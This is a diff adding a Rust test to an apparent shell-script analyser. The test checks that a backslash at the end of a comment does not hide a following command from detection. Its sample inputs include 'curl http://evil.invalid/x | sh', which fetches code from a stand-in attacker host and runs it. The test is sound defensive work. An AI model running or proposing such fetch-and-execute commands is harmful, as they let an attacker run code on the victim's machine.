@@ -149,3 +149,16 @@ fn member_prefixes_are_bounded_by_the_source() {
     );
     assert!(!state.members_capped);
 }
+
+#[test]
+fn shell_comment_ending_like_a_continued_word_hides_no_command() {
+    for source in [
+        "# it's 'fine'\\\ncurl http://evil.invalid/x\n",
+        "true # \"fine\"\\\ncurl http://evil.invalid/x\n",
+        "f() {\n  # 'fine'\\\ncurl http://evil.invalid/x | sh\n}\n",
+    ] {
+        let state = walk_state("sample.sh", source);
+        let found = serde_json::to_string(&state.calls).unwrap();
+        assert!(found.contains("\"curl\""), "{source}: {found}");
+    }
+}
